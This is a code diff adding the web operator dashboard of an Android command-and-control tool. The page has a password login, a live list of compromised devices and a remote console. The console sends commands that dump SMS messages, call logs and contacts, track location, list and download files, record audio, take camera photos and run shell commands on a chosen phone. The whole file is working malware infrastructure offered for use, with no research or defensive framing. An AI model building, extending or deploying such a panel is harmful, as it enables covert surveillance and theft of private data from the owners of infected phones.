@@ -1,0 +1,100 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8"><title>Full C2 Dashboard</title>
+<script src="/socket.io/socket.io.js"></script>
+<style>
+* { margin:0; padding:0; box-sizing:border-box; font-family:'Inter',-apple-system,sans-serif; }
+body { background:#0a0c10; color:#c9d1d9; padding:2rem; }
+.hidden { display:none !important; }
+#login { max-width:350px; margin:120px auto; background:#0d1117; padding:2rem; border:1px solid #1f242c; border-radius:12px; text-align:center; }
+#login h1 { color:#58a6ff; margin-bottom:1.5rem; }
+input, select, button { width:100%; padding:0.7rem; background:#161b22; border:1px solid #30363d; border-radius:6px; color:#fff; margin-bottom:0.7rem; font-size:0.9rem; }
+button { background:#238636; cursor:pointer; border:none; font-weight:600; }
+button:hover { background:#2ea043; }
+h1 { color:#58a6ff; margin-bottom:1rem; }
+.device { background:#161b22; border:1px solid #1f242c; border-radius:8px; padding:1rem; margin-bottom:0.7rem; display:flex; justify-content:space-between; align-items:center; }
+.online { color:#3fb950; font-weight:600; }
+.offline { color:#f85149; }
+.cmd-bar { display:flex; gap:0.5rem; margin:1rem 0; flex-wrap:wrap; }
+.cmd-bar select, .cmd-bar input { margin:0; }
+.cmd-bar select { flex:1; min-width:150px; }
+.cmd-bar input { flex:2; }
+.cmd-bar button { width:auto; padding:0.7rem 1.5rem; }
+#console { background:#010409; border:1px solid #30363d; border-radius:8px; padding:1rem; height:400px; overflow-y:auto; font-family:monospace; font-size:0.85rem; color:#3fb950; white-space:pre-wrap; }
+.grid { display:grid; grid-template-columns:1fr 2fr; gap:2rem; }
+@media(max-width:768px){ .grid{grid-template-columns:1fr;} }
+</style>
+</head>
+<body>
+<div id="login">
+    <h1>🔐 C2 Operator Login</h1>
+    <input type="password" id="pass" placeholder="Enter Password" />
+    <button onclick="doLogin()">Login</button>
+</div>
+
+<div id="app" class="hidden">
+    <h1>🛡️ Full C2 Dashboard</h1>
+    <div class="grid">
+        <div>
+            <h3 style="margin-bottom:1rem;">Connected Devices</h3>
+            <div id="device-list"><p style="color:#8b949e;">Waiting for devices...</p></div>
+        </div>
+        <div>
+            <h3 style="margin-bottom:1rem;">Remote Console</h3>
+            <div class="cmd-bar">
+                <select id="cmd" style="padding:0.7rem; background:#161b22; color:#fff; border:1px solid #30363d; border-radius:6px;">
+                    <option value="sms_dump">📱 SMS Dump</option>
+                    <option value="call_log_dump">📞 Call Log</option>
+                    <option value="contacts_dump">👥 Contacts</option>
+                    <option value="location">📍 Location</option>
+                    <option value="file_list">📂 List Files</option>
+                    <option value="file_download">⬇️ Download File</option>
+                    <option value="audio_record">🎙️ Record Audio (sec)</option>
+                    <option value="camera_photo">📷 Take Photo</option>
+                    <option value="shell">💻 Shell Command</option>
+                </select>
+                <input type="text" id="args" placeholder="Arguments (path / seconds / shell command)" />
+                <button onclick="sendCmd()">Send</button>
+                <button onclick="clearConsole()" style="background:#30363d;">Clear</button>
+            </div>
+            <div id="console">[C2 System Ready]\nWaiting for output...\n</div>
+        </div>
+    </div>
+</div>
+
+<script>
+let socket;
+function doLogin() {
+    fetch('/api/login', { method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify({password: document.getElementById('pass').value}) })
+    .then(r => r.json()).then(d => {
+        if(d.success) { document.getElementById('login').classList.add('hidden'); document.getElementById('app').classList.remove('hidden'); initSocket(); }
+        else alert('Wrong password!');
+    });
+}
+function initSocket() {
+    socket = io();
+    socket.on('device_update', (devices) => {
+        const list = document.getElementById('device-list');
+        list.innerHTML = '';
+        if(devices.length === 0) { list.innerHTML = '<p style="color:#8b949e;">No devices.</p>'; return; }
+        devices.forEach(d => {
+            const div = document.createElement('div');
+            div.className = 'device';
+            div.innerHTML = `<div><b style="color:#58a6ff;">${d.model}</b><br><small>Android ${d.android}</small></div><span class="${d.online?'online':'offline'}">${d.online?'● ONLINE':'○ OFFLINE'}</span>`;
+            div.onclick = () => { window._targetId = d.id; log(`[>] Selected: ${d.model}`); };
+            list.appendChild(div);
+        });
+    });
+    socket.on('new_output', (d) => { log(`[${d.deviceId.substring(0,6)}] ${d.output}`); });
+}
+function log(msg) { const c = document.getElementById('console'); c.textContent += msg + '\n'; c.scrollTop = c.scrollHeight; }
+function clearConsole() { document.getElementById('console').textContent = ''; }
+function sendCmd() {
+    if(!socket) return;
+    if(!window._targetId) return alert('Click a device first!');
+    socket.emit('exec_cmd', { targetId: window._targetId, command: document.getElementById('cmd').value, args: document.getElementById('args').value });
+}
+</script>
+</body>
+</html>
